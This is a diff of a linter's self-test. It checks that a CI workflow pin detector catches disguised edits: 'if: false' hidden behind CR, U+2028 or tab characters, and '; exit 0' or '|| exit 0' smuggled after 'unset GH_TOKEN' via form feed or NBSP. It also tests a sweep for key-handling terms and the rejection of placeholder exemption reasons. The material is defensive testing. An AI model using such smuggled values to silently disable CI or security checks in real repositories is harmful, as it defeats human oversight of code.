+                    ("a CR inside a comment line", sub(JOB, JOB + "    # x\r    if: false\n")),
+                    ("CRLF line ends", T.replace("\n", "\r\n")),
+                    ("a form feed after a code line", sub(UN, "          unset GH_TOKEN\x0c# ; exit 0\n")),
+                    ("an NBSP before a `#`", sub(UN, UN + "  \u00a0# || exit 0\n")),
+                    ("a U+2028 inside a comment line", sub(JOB, JOB + "    # x\u2028    if: false\n")),
+                    ("a tab-indented comment line", sub(JOB, JOB + "\t# x\n"))]:
+                assert text != T, name
+                expect("workflow pin: %s is caught" % name, bool(lw(text)), True)
+            expect("workflow pin: the failure shows a diff", "+    if : false" in lw(sub(JOB, JOB + "    if : false\n"))[0], True)
 
         def sweep_repo(files, listed="notes-core/\n", exempt=""):
             r = new_repo()
@@ -1221,9 +1434,9 @@ def self_test():
                    ("src/new.rs" in out, "src/quiet.rs" in out), (True, False))
             r = sweep_repo(dict(hit, **{"src/new.rs": "let mnemonic = 1;\n"}), listed="notes-core/\nsrc/new.rs\n")
             expect("sweep: a listed hit exits 0", sw(r)[0], 0)
-            r = sweep_repo(dict(hit, **{"src/new.rs": "let mnemonic = 1;\n"}), exempt="src/new.rs a label, no key\n")
+            r = sweep_repo(dict(hit, **{"src/new.rs": "let mnemonic = 1;\n"}), exempt="src/new.rs a caption label that names a key, no key handled\n")
             expect("sweep: an exempted hit exits 0", sw(r)[0], 0)
-            r = sweep_repo(dict(hit, **{"src/new.rs": "let x = 1;\n"}), exempt="src/new.rs a label, no key\n")
+            r = sweep_repo(dict(hit, **{"src/new.rs": "let x = 1;\n"}), exempt="src/new.rs a caption label that names a key, no key handled\n")
             expect("sweep: an exemption that matches no hit (stale) exits 1", sw(r)[0], 1)
             r = sweep_repo(dict(hit, **{"gen/g.rs": "let mnemonic = 1;\n"}))
             expect("sweep: a named generated file is skipped", sw(r, generated=("gen/g.rs",))[0], 0)
@@ -1232,10 +1445,29 @@ def self_test():
             expect("sweep: a tree with nothing to sweep exits 2", sw(r)[0], 2)
             r = sweep_repo(dict(hit, **{"notes-core/b.rs": "fn b() {}\n", "src/z.rs": "fn z() {}\n"}), listed="notes-core/a.rs\nsrc/z.rs\n")
             expect("sweep: a listed source file with no key term exits 1", sw(r)[0], 1)
-            r = sweep_repo(dict(hit, **{"src/new.rs": "let mnemonic = 1;\n"}), listed="notes-core/\nsrc/new.rs\n", exempt="src/new.rs twice\n")
+            r = sweep_repo(dict(hit, **{"src/new.rs": "let mnemonic = 1;\n"}), listed="notes-core/\nsrc/new.rs\n", exempt="src/new.rs listed and exempted at once\n")
             expect("sweep: an exact exemption of a listed file exits 1", sw(r)[0], 1)
             r = sweep_repo(dict(hit, **{"src/new.rs": "let mnemonic = 1;\n"}), exempt="src/new.rs\n")
             expect("sweep: an exemption without a reason is an error (exit 2 path)", sw(r)[0], None)
+            for ph in ("TODO", "tbd", "n/a", "-", "...", "see above", "reason", "FIXME: write this later", "a label", "x y z w"):
+                r = sweep_repo(dict(hit, **{"src/new.rs": "let mnemonic = 1;\n"}), exempt="src/new.rs %s\n" % ph)
+                expect("sweep: a placeholder reason %r is an error (exit 2 path)" % ph, sw(r)[0], None)
+            expect("reason: a real reason passes", real_reason("a placeholder screen; the hit is a label that says entropy."), True)
+            r = sweep_repo(dict(hit, **{"src/gone.rs": "let mnemonic = 1;\n", "src/dir.rs": "fn d() {}\n"}))
+            os.remove(os.path.join(r, "src", "gone.rs"))
+            os.remove(os.path.join(r, "src", "dir.rs"))
+            os.mkdir(os.path.join(r, "src", "dir.rs"))
+            code, out = sw(r)
+            expect("sweep: a tracked file that cannot be read is a problem, not a skip",
+                   (code, "src/gone.rs" in out, "src/dir.rs" in out, "2 problems" in out), (1, True, True, True))
+            r = sweep_repo(dict(hit, **{"src/a.rs": "// the keychain backend\n", "src/b.rs": "fn ecdh() {}\n",
+                                        "src/c.rs": "// argon2id\n", "src/d.rs": "// RECOVERY PHRASE\n", "src/e.kt": "val ks = \"AndroidKeystore\"\n",
+                                        "src/f.rs": "// SIGHASH_ALL\n", "src/g.rs": "use bitcoin::bip32;\n", "src/h.rs": "// HMAC\n"}))
+            code, out = sw(r)
+            expect("sweep: the widened terms (bare keychain, ECDH, argon2, RECOVERY PHRASE, Keystore, SIGHASH, bip32, HMAC) hit",
+                   [f for f in ("src/a.rs", "src/b.rs", "src/c.rs", "src/d.rs", "src/e.kt", "src/f.rs", "src/g.rs", "src/h.rs") if f not in out], [])
+            r = sweep_repo(dict(hit, **{"src/j.rs": "// no status-code jargon here\n"}))
+            expect("sweep: \"jargon\" is not an argon hit", sw(r)[0], 0)
             r = sweep_repo(dict(hit, **{"Foo.swift": "let k = Cipher\n", "a/b/AndroidManifest.xml": "<application android:allowBackup=\"true\"/>\n", "x.entitlements": "<key>keychain-access-groups</key>\n"}))
             code, out = sw(r)
             expect("sweep: Swift sources, Android manifests and entitlements are swept",
